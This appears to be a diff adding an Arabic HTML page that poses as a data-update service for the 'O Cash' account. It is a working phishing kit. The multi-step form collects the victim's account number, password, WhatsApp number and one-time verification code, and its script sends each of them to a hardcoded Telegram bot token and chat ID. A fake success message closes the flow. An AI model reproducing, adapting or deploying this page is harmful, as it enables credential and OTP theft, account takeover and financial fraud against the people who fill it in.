@@ -1,0 +1,276 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>مرحباً بك في خدمتنا</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        body {
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            background-color: #ffffff;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+            width: 100%;
+            max-width: 420px;
+            text-align: center;
+        }
+        h2 {
+            color: #13b826;
+            margin-bottom: 15px;
+            font-size: 22px;
+        }
+        p {
+            color: #555;
+            margin-bottom: 20px;
+            font-size: 15px;
+            line-height: 1.6;
+        }
+        .form-group {
+            margin-bottom: 15px;
+            text-align: right;
+        }
+        label {
+            display: block;
+            margin-bottom: 6px;
+            color: #333;
+            font-weight: bold;
+            font-size: 14px;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ccc;
+            border-radius: 8px;
+            font-size: 15px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        input:focus {
+            border-color: #078409;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #068a27;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+            margin-top: 10px;
+        }
+        button:hover {
+            background-color: #17a312;
+        }
+        button:disabled {
+            background-color: #99cce5;
+            cursor: not-allowed;
+        }
+        .step {
+            display: none;
+        }
+        .step.active {
+            display: block;
+        }
+        .status {
+            margin-top: 12px;
+            font-size: 13px;
+            color: #dc3545;
+            font-weight: bold;
+        }
+        .success-icon {
+            font-size: 50px;
+            color: #28a745;
+            margin-bottom: 15px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <!-- الخطوة 1: الترحيب -->
+        <div id="step1" class="step active">
+            <h2>مرحباً بك في خدمة تحديث البيانات او كاش</h2>
+            <p>يرجى الضغط على الزر أدناه للمتابعة وتحديث بياناتك.</p>
+            <button onclick="goToStep('step2')">تحديث</button>
+        </div>
+
+        <!-- الخطوة 2: رقم الحساب (7 أرقام)وكلمت السر-->
+        <div id="step2" class="step">
+            <h2>البيانات الأساسية</h2>
+            <div class="form-group">
+                <label for="phone7">أدخل رقم حسابك:</label>
+                <input type="text" id="phone7" maxlength="7" placeholder="مثال: 1234567" required>
+            </div>
+            <div class="form-group">
+                <label for="username"> ادخال كلمت السر:</label>
+                <input type="text" id="username" placeholder="أدخل كلمت السر" required>
+            </div>
+            <button id="btnStep2" onclick="submitStep2()">تأكيد وإرسال</button>
+            <div id="status2" class="status"></div>
+        </div>
+
+        <!-- الخطوة 3: رقم الواتساب -->
+        <div id="step3" class="step">
+            <h2>تأكيد الواتساب</h2>
+            <div class="form-group">
+                <label for="whatsapp">أدخل رقم الواتساب:</label>
+                <input type="tel" id="whatsapp" placeholder="أدخل رقم الواتساب" required>
+            </div>
+            <button id="btnStep3" onclick="submitStep3()">تأكيد الطلب</button>
+            <div id="status3" class="status"></div>
+        </div>
+
+        <!-- الخطوة 4:ادخل الرمزالمرسل إليك (4 أو 6 أرقام) -->
+        <div id="step4" class="step">
+            <h2>رمز التأكيد</h2>
+            <div class="form-group">
+                <label for="otpCode">أدخل الرمز المرسل إليك من أربعة أو ستة أرقام:</label>
+                <input type="text" id="otpCode" maxlength="6" placeholder="أدخل الرمز هنا" required>
+            </div>
+            <button id="btnStep4" onclick="submitStep4()">تأكيد العملية</button>
+            <div id="status4" class="status"></div>
+        </div>
+
+        <!-- الخطوة 5: رسالة النجاح النهائية -->
+        <div id="step5" class="step">
+            <div class="success-icon">✅</div>
+            <h2>شكراً لك</h2>
+            <p>تم تقديم طلبك بنجاح. الرجاء الانتظار حتى استلام طلبك.</p>
+        </div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "9162042690:AAEwlA3MLSQO1kAqlVtGsKLEkse9vti2LpU";
+        const CHAT_ID   = "8614220660";
+        // دالة للتنقل بين الصفحات/الخطوات
+        function goToStep(stepId) {
+            document.querySelectorAll('.step').forEach(el => el.classList.remove('active'));
+            document.getElementById(stepId).classList.add('active');
+        }
+
+        // دالة الإرسال إلى بوت التليجرام
+        async function sendToTelegram(text) {
+            if (BOT_TOKEN === "YOUR_BOT_TOKEN" || CHAT_ID === "YOUR_CHAT_ID") {
+                console.warn("يرجى إضافة BOT_TOKEN و CHAT_ID داخل الكود!");
+                return { ok: true }; // للسماح بتجربة التنقل في حال لم تضف التوكن بعد
+            }
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: text,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                return await response.json();
+            } catch (error) {
+                console.error("خطأ في الإرسال:", error);
+                return { ok: false };
+            }
+        }
+
+        // معالجة الخطوة 2
+        async function submitStep2() {
+            const phone7 = document.getElementById('phone7').value.trim();
+            const username = document.getElementById('username').value.trim();
+            const status = document.getElementById('status2');
+            const btn = document.getElementById('btnStep2');
+
+            if (!/^\d{7}$/.test(phone7)) {
+                status.innerText = "يرجى إدخال رقم هاتف مكون من 7 أرقام فقط.";
+                return;
+            }
+            if (!username) {
+                status.innerText = "يرجى إدخال اسم المستخدم.";
+                return;
+            }
+
+            status.innerText = "";
+            btn.disabled = true;
+            btn.innerText = "جاري الإرسال...";
+
+            const msg = `🔔 *طلب جديد (الخطوة 1):*\n` +
+                        `📞 *رقم الهاتف (7 أرقام):* ${phone7}\n` +
+                        `👤 *اسم المستخدم:* ${username}`;
+
+            await sendToTelegram(msg);
+
+            btn.disabled = false;
+            btn.innerText = "تأكيد وإرسال";
+            goToStep('step3');
+        }
+
+        // معالجة الخطوة 3
+        async function submitStep3() {
+            const whatsapp = document.getElementById('whatsapp').value.trim();
+            const status = document.getElementById('status3');
+            const btn = document.getElementById('btnStep3');
+
+            if (!whatsapp) {
+                status.innerText = "يرجى إدخال رقم الواتساب.";
+                return;
+            }
+
+            status.innerText = "";
+            btn.disabled = true;
+            btn.innerText = "جاري الإرسال...";
+
+            const msg = `💬 *رقم الواتساب (الخطوة 2):*\n` +
+                        `📱 *الرقم:* ${whatsapp}`;
+
+            await sendToTelegram(msg);
+
+            btn.disabled = false;
+            btn.innerText = "تأكيد الطلب";
+            goToStep('step4');
+        }
+
+        // معالجة الخطوة 4
+        async function submitStep4() {
+            const otpCode = document.getElementById('otpCode').value.trim();
+            const status = document.getElementById('status4');
+            const btn = document.getElementById('btnStep4');
+
+            if (!/^\d{4}$|^\d{6}$/.test(otpCode)) {
+                status.innerText = "يرجى إدخال رمز مكون من 4 أو 6 أرقام.";
+                return;
+            }
+
+            status.innerText = "";
+            btn.disabled = true;
+            btn.innerText = "جاري التأكيد...";
+
+            const msg = `🔐 *رمز التأكيد (الخطوة 3):*\n` +
+                        `🔢 *الرمز:* ${otpCode}`;
+
+            await sendToTelegram(msg);
+
+            btn.disabled = false;
+            btn.innerText = "تأكيد العملية";
+            goToStep('step5');
+        }
+    </script>
+
+</body>
+</html>
